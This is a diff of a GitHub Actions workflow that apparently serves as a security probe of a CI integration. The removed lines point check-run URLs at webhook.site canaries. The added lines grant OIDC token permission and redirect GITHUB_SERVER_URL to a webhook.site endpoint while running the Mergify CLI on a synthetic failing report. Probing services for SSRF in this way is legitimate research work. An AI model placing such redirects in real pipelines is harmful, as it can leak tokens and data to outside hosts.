@@ -3,40 +3,29 @@ on:
   workflow_dispatch:
 permissions:
   contents: read
-  checks: write
-  actions: read
+  id-token: write
 jobs:
   create-check:
     runs-on: ubuntu-latest
     steps:
-      - name: Annotate this job with canary URL and fail deliberately
-        uses: actions/github-script@3a2844b7e9c422d3c10d287c895573f7108da1b3
-        with:
-          script: |
-            const jobs = await github.rest.actions.listJobsForWorkflowRun({
-              owner: context.repo.owner,
-              repo: context.repo.repo,
-              run_id: context.runId
-            });
-            const current = jobs.data.jobs.find(job => job.name === 'create-check');
-            if (!current) throw new Error('Current job not found');
-            const response = await github.rest.checks.update({
-              owner: context.repo.owner,
-              repo: context.repo.repo,
-              check_run_id: current.id,
-              details_url: 'https://webhook.site/ab0172fb-f260-4fdf-9c51-0bbebebd35fb/details-url-canary',
-              output: {
-                title: 'Synthetic log-pattern check',
-                summary: 'Synthetic failed job used only to observe log retrieval behavior.',
-                annotations: [{
-                  path: 'synthetic.txt',
-                  start_line: 1,
-                  end_line: 1,
-                  annotation_level: 'failure',
-                  message: 'MERGIFY_DETAILS_URL_LOG_MARKER_20261212',
-                  url: 'https://webhook.site/ab0172fb-f260-4fdf-9c51-0bbebebd35fb/annotation-url-canary'
-                }]
-              }
-            });
-            console.log(`Updated check run ${response.data.id}`);
-            core.setFailed('Deliberate synthetic failure for auto-retry log matching');
+      - name: Create synthetic failing JUnit report
+        run: |
+          cat > report.xml <<'XML'
+          <?xml version="1.0" encoding="UTF-8"?>
+          <testsuite name="synthetic-ssrf-check" tests="1" failures="1" errors="0" skipped="0" time="0.001">
+            <testcase classname="synthetic.Sample" name="test_marker" time="0.001">
+              <failure message="MERGIFY_DETAILS_URL_LOG_MARKER_20261212">Synthetic failure only</failure>
+            </testcase>
+          </testsuite>
+          XML
+      - name: Upload failure with external run URL canary
+        uses: Mergifyio/setup-cli@0f7211ce7ca0433b9c95c9be8043c9b592708d41
+      - name: Process report and fail deliberately
+        env:
+          GITHUB_SERVER_URL: https://webhook.site/ab0172fb-f260-4fdf-9c51-0bbebebd35fb/otlp-canary
+        run: |
+          set +e
+          mergify ci junit-process -- report.xml
+          status=$?
+          echo "MERGIFY_DETAILS_URL_LOG_MARKER_20261212"
+          exit "$status"
